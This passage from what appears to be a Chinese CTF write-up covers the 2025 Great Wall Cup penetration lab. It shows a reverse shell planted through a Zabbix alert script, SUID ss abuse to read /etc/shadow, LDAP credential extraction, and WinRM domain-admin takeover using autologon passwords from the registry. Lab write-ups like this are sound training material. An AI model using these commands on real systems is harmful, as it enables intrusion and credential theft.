+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213134529-6c5f9454-264b-4279-bac0-7aa9ecb0050c.png" srcset="/img/loading.gif" lazyload></p>
+<p>链路这边直接选反弹shell</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213146183-85e49c9c-2bf4-4682-a8d2-4e5bcebc2f0a.png" srcset="/img/loading.gif" lazyload></p>
+<p>在下边把ip和port一填就好了</p>
+<p>成功反弹shell拿到内网这台机子的shell</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">python3 -c &#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;<br></code></pre></td></tr></table></figure>
+
+<p>升级成tty的shell</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213332750-7429ea10-f93e-4713-af13-c194eb8779fa.png" srcset="/img/loading.gif" lazyload></p>
+<h3 id="8，读取flag2"><a href="#8，读取flag2" class="headerlink" title="8，读取flag2"></a>8，读取flag2</h3><!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213442466-82d8bde4-bbba-496a-93dd-a308f77396bf.png" srcset="/img/loading.gif" lazyload></p>
+<p>成功拿到第二个flag</p>
+<h2 id="flag3"><a href="#flag3" class="headerlink" title="flag3"></a>flag3</h2><p>OK，我们继续看剩下几台内网机子，看172.16.22.14吧</p>
+<p>172.16.22.14开着80和22，80是Apache的默认页</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213659378-0c1a68fb-6668-4121-a495-45efb46214c9.png" srcset="/img/loading.gif" lazyload></p>
+<p>我们之前flag2的过程里已经搭建好了代理隧道，直接利用那个代理去打这台机子即可</p>
+<p>如果觉得全局代理太慢也可以指定拉，都可以其实</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs plain">ssh -i ~/.ssh/gw_ed25519 -N -L 8080:172.16.22.14:80 \<br>  -o ServerAliveInterval=10 -o ServerAliveCountMax=3 \<br>  root@8.130.159.121<br></code></pre></td></tr></table></figure>
+
+
+
+
+
+<h3 id="1，寻找漏洞点"><a href="#1，寻找漏洞点" class="headerlink" title="1，寻找漏洞点"></a>1，寻找漏洞点</h3><p>当然是先看开着的80端口了，毕竟22端口我们暂时无法利用</p>
+<p>80端口fscan已经嗅探过了是Apache2 Ubuntu Default Page，我们访问看看</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796214000767-221a58a1-af86-4cda-afce-6b6db3258705.png" srcset="/img/loading.gif" lazyload></p>
+<p>确实和嗅探的一致，扫一下服务在什么路径</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">dirsearch --proxy socks5h://127.0.0.1:1080 -u http://172.16.22.14:80/<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796214703289-ab68ec70-14a1-46b6-a744-1ada55974a0f.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以看到有zabbix服务，访问一下</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796214897613-98130eab-f09c-4dfc-8afb-5a0b3fe19968.png" srcset="/img/loading.gif" lazyload></p>
+<p>是一个登录页面，先找一下发现没有别的内容了，就这一个登录页面</p>
+<p>所以我们的目标确认是进入后台了</p>
+<h3 id="2，进入后台"><a href="#2，进入后台" class="headerlink" title="2，进入后台"></a>2，进入后台</h3><p>发现其实是默认的弱口令Admin:zabbix</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796215186747-f16378a1-64cf-4d53-8527-9adf17b7e115.png" srcset="/img/loading.gif" lazyload></p>
+<p>成功进入后台</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216292032-b4418a50-93c9-4018-ab06-6814cf3c4f6d.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现这边告警可以直接创建脚本执行</p>
+<p>我们直接在这边执行反弹shell的命令其实就好了</p>
+<h3 id="3，反弹shell"><a href="#3，反弹shell" class="headerlink" title="3，反弹shell"></a>3，反弹shell</h3><p>在第一台机子监听一下4444端口</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">nc -nvlp 4444<br></code></pre></td></tr></table></figure>
+
+<p>然后我们往脚本里塞入反弹shell的命令</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">setsid /bin/bash -c &#x27;/bin/bash -i &gt;&amp; /dev/tcp/172.16.22.12/4444 0&gt;&amp;1&#x27; &gt;/dev/null 2&gt;&amp;1 &amp;<br></code></pre></td></tr></table></figure>
+
+<p>我们这边需要setsid，因为Zabbix给脚本有执行时间上限，如果不加的话30秒之后就断了</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216379269-36724f9c-ff63-44bf-ae8e-bd15864d8ebd.png" srcset="/img/loading.gif" lazyload></p>
+<p>我们来仪表盘让server执行一下脚本</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216263285-9b7d66e3-def4-4cc3-b639-77bce3a64a88.png" srcset="/img/loading.gif" lazyload></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">python3 -c &#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216433012-2c2d185d-33e1-447b-8317-19e2f6cb6b5f.png" srcset="/img/loading.gif" lazyload></p>
+<p>升级tty脚本，成功反弹shell</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216491680-0c42c5ff-463d-48e4-82bf-e6dc2b79b634.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现我们能看见flag在根目录，但是由于我们权限不足，无法读取</p>
+<p>因此我们需要提权，或者至少以root权限读到flag</p>
+<h3 id="4，读取flag3"><a href="#4，读取flag3" class="headerlink" title="4，读取flag3"></a>4，读取flag3</h3><p>这边我们先进行基础探测，看看有没有提权点</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">find / -perm -4000 -type f 2&gt;/dev/null<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796216594839-567d27cf-5db1-41cd-b52a-5e35883414bd.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现了不应该拥有suid权限的ss命令</p>
+<p>我们可以在这边找命令</p>
+<!-- 这是一个链接，标题为：https://gtfobins.org/ -->
+<p><a target="_blank" rel="noopener" href="https://gtfobins.org/">https://gtfobins.org/</a></p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796217275549-d167c0b1-810f-4cbb-8cc1-b6357e628d6d.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以看到这边直接给了ss的用法，不过只有读取文件的命令</p>
+<p>看来没法直接考这个拿到root shell</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">ss -a -F /flag.txt <br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796217458385-96476a7d-e8bf-40f1-a096-823d565277f0.png" srcset="/img/loading.gif" lazyload></p>
+<p>不过读取flag还是能做到的</p>
+<p>得到了flag</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">ss -a -F /etc/shadow<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796217530677-c1fe436a-c6c5-41b8-83df-b07dd1bde38d.png" srcset="/img/loading.gif" lazyload></p>
+<p>ss只泄露第一行，不过我们shadow文件的root密码正好就第一行</p>
+<p>所以我们也可以在这边试试看能不能爆破出root密码</p>
+<p>不过成功率还是要看密码复杂度，这个太复杂，rockyou没能爆破出来</p>
+<p>我们只能继续看flag4了</p>
+<h2 id="flag4"><a href="#flag4" class="headerlink" title="flag4"></a>flag4</h2><p>最后flag4应该就是那个最后一台机子了</p>
+<p>就是172.16.22.41</p>
+<p>它开着445、88、389和5985，88是Kerberos，fscan直接认出来是个域控，域名叫ZWFW</p>
+<h3 id="1，flag3的线索"><a href="#1，flag3的线索" class="headerlink" title="1，flag3的线索"></a>1，flag3的线索</h3><!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796220418817-3f2c3575-7afd-4fe5-acc6-f4e302846667.png" srcset="/img/loading.gif" lazyload></p>
+<p>在Zabbix我们还发现存在个用户ldapadmin</p>
+<p>联想到我们之前就发现过域控机子有389端口的LDAP服务，怀疑可能有用</p>
+<p>我们看看这个用户有没有什么信息，不过这边直接看看不见</p>
+<p>想看具体信息，想到既然是zabbix应该是有数据库的，所以我们在靶机看看</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796220803390-01f10907-5c59-416b-a8a9-fcfa5ab8a8e1.png" srcset="/img/loading.gif" lazyload></p>
+<p>确实开着mysql服务</p>
+<p>我们查询一下表，由于zabbix后台是默认弱口令，猜测数据库也是</p>
+<p>发现账密为zabbix:password</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">mysql -h127.0.0.1 -uzabbix -ppassword -D zabbix<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796221289504-990a32fc-b5fe-4e4f-b0bb-1bc9a3f2f1cb.png" srcset="/img/loading.gif" lazyload></p>
+<p>我们进入mysql交互模式（请注意这边必须是tty终端才行</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs plain">select userid, username, userdirectoryid, roleid<br>from users<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796221382176-3b3cb832-0f7a-4537-95ec-bc4595ab471e.png" srcset="/img/loading.gif" lazyload></p>
+<p>我们发现了userdirectoryid有两种，NULL和1</p>
+<p>NULL有Admin和guest，应该是本机的，另外都是1，我们看看1是干啥的</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">select * from userdirectory where userdirectoryid=1\G<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796221720244-1d5ac22b-9877-4d27-b61c-ba405bf7a5d8.png" srcset="/img/loading.gif" lazyload></p>
+<p>说是idp_type&#x3D;1，是LDAP</p>
+<p>我们看看LDAP的连接细节</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">select * from userdirectory_ldap where userdirectoryid=1\G<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796221779522-4c7da7ef-e0a4-4ac4-a04a-04634bbb99b2.png" srcset="/img/loading.gif" lazyload></p>
+<p>到了这边就很明确了，这个1就是域控那台机子的LDAP服务</p>
+<p>这边还直接给了ldap的绑定密码</p>
+<h3 id="2，查看LDAP配置"><a href="#2，查看LDAP配置" class="headerlink" title="2，查看LDAP配置"></a>2，查看LDAP配置</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs plain">ssh -i ~/.ssh/gw_ed25519 -N \<br>  -L 127.0.0.1:11390:172.16.22.41:389 \<br>  -L 127.0.0.1:15985:172.16.22.41:5985 \<br>  -o ServerAliveInterval=10 -o ServerAliveCountMax=3 \<br>  root@8.130.159.121<br></code></pre></td></tr></table></figure>
+
+<p>我们动态转发一下，方便我们直接在本机访问，主要是我们的机子工具多一些</p>
+<p>然后我们尝试通过ldap的凭据查看域里边的一些数据</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br></pre></td><td class="code"><pre><code class="hljs plain">from ldap3 import Server, Connection, SIMPLE<br><br>HOST, PORT = &quot;127.0.0.1&quot;, 11390<br>USER = &quot;CN=ldapadmin,OU=Zabbix,DC=zwfw,DC=com&quot;<br>PWD = &quot;XpVLGkQHm8&quot;<br>BASE = &quot;DC=zwfw,DC=com&quot;<br><br>srv = Server(HOST, port=PORT, get_info=None)<br>c = Connection(srv, user=USER, password=PWD, authentication=SIMPLE, receive_timeout=20)<br>print(&quot;bind:&quot;, c.bind())<br><br>c.search(BASE, &quot;(sAMAccountName=ldapadmin)&quot;, attributes=[&quot;sAMAccountName&quot;, &quot;memberOf&quot;])<br>e = c.entries[0]<br>print(&quot;ldapadmin memberOf:&quot;, &quot;, &quot;.join(str(x) for x in e.memberOf))<br><br>for gname in [&quot;zabbix_admin&quot;, &quot;Remote Management Users&quot;, &quot;Domain Admins&quot;]:<br>    c.search(BASE, f&quot;(&amp;(objectClass=group)(cn=&#123;gname&#125;))&quot;, attributes=[&quot;cn&quot;, &quot;member&quot;])<br>    if c.entries:<br>        members = c.entries[0].member.values if c.entries[0].member else []<br>        print(f&quot;&#123;gname&#125; (&#123;len(members)&#125;):&quot;, &quot;, &quot;.join(str(m) for m in members[:6]))<br><br>c.search(BASE, &quot;(objectClass=user)&quot;, attributes=[&quot;sAMAccountName&quot;])<br>names = [str(x.sAMAccountName) for x in c.entries]<br>print(f&quot;users (&#123;len(names)&#125;):&quot;, &quot;, &quot;.join(names[:14]), &quot;...&quot;)<br>c.unbind()<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796222586258-5a3977e1-3938-4059-975d-320fff1a6184.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以看到这边写了我们LDAP认证成功</p>
+<p>展示了ldapadmin直接属于zabbix_admin组</p>
+<p>且这个组本身是Remote Management Users的成员</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">ldapadmin ∈ zabbix_admin ∈ Remote Management Users<br></code></pre></td></tr></table></figure>
+
+
+
+<h3 id="3，WinRM登录"><a href="#3，WinRM登录" class="headerlink" title="3，WinRM登录"></a>3，WinRM登录</h3><p>我们知道Windows 签发登录令牌时会把嵌套组一层层展开，所以ldapadmin实际拥有Remote Management Users的权限</p>
+<p>即其属于WinRM远程管理的准入组</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs plain">$pw   = ConvertTo-SecureString &#x27;XpVLGkQHm8&#x27; -AsPlainText -Force<br>$cred = New-Object System.Management.Automation.PSCredential(&#x27;zwfw\ldapadmin&#x27;, $pw)<br>Invoke-Command -ComputerName 127.0.0.1 -Port 15985 -Credential $cred `<br>  -Authentication Negotiate -ScriptBlock &#123; whoami &#125;<br></code></pre></td></tr></table></figure>
+
+<p>我们可以用刚刚那组凭据来对转发到本地的WinRM连接看看，验证一下</p>
+<p>顺便执行whoami来验证当前登录的身份</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796222939513-40f3d2b9-9073-4efd-aac5-936cd1cb97ed.png" srcset="/img/loading.gif" lazyload></p>
+<p>成功有了回显，说明了我现在已经可以在域控上以ldapadmin的身份来执行命令了</p>
+<p>但是还不是域管的身份，我们继续探查</p>
+<h3 id="4，寻找域管凭据"><a href="#4，寻找域管凭据" class="headerlink" title="4，寻找域管凭据"></a>4，寻找域管凭据</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs plain">Invoke-Command -ComputerName 127.0.0.1 -Port 15985 -Credential $cred `<br>  -Authentication Negotiate -ScriptBlock &#123;<br>    reg query &#x27;HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&#x27; /v DefaultUserName<br>    reg query &#x27;HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&#x27; /v DefaultPassword<br>    reg query &#x27;HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&#x27; /v AutoAdminLogon<br>  &#125;<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796223352512-f2cea570-b740-4b49-a33a-8eac7cb2ee92.png" srcset="/img/loading.gif" lazyload></p>
+<p>探查看看系统配置的默认登录用户名、默认登录密码和是否开启开机自动登录</p>
+<p>发现AutoAdminLogon是1，即开着开机自动登录</p>
+<p>而在这种情况下Windows会把密码以明文形式存在注册表里</p>
+<p>而这个我们能读到</p>
+<p>所以我们在注册表里成功得到了域管的账密</p>
+<p>那自然可以以域管身份登录了</p>
+<h3 id="5，读取flag4"><a href="#5，读取flag4" class="headerlink" title="5，读取flag4"></a>5，读取flag4</h3><p>我们直接以域管身份登录看看</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs plain">$pw2   = ConvertTo-SecureString &#x27;a4Z6FcRYSp6LLSGO&#x27; -AsPlainText -Force<br>$cred2 = New-Object System.Management.Automation.PSCredential(&#x27;ZWFW\administrator&#x27;, $pw2)<br>Invoke-Command -ComputerName 127.0.0.1 -Port 15985 -Credential $cred2 `<br>  -Authentication Negotiate -ScriptBlock &#123;  whoami  &#125;<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796223593863-5cd3066d-cf41-4f2c-aff9-d59a87114b6c.png" srcset="/img/loading.gif" lazyload></p>
+<p>成功登录，于是我们就可以直接读取flag了</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs plain">Invoke-Command -ComputerName 127.0.0.1 -Port 15985 -Credential $cred2 `<br>  -Authentication Negotiate -ScriptBlock &#123; cmd /c &#x27;type C:\Users\Administrator\Desktop\flag.txt&#x27; &#125;<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796223610251-b724ec86-a0a2-4d8e-a4f7-c717676f0d2e.png" srcset="/img/loading.gif" lazyload></p>
+<p>成功得到flag4</p>
+<p>（其实也可以进交互式Enter-PSSession 127.0.0.1 -Port 15985 -Credential $c -Authentication Negotiate，不过这一套域控也没什么命令，直接写好像差不多）</p>
+<h2 id="尾语："><a href="#尾语：" class="headerlink" title="尾语："></a>尾语：</h2><p>全部交完之后就可以获取我们的2025长城杯的徽章了</p>
+<!-- 这是一张图片，ocr 内容为： -->
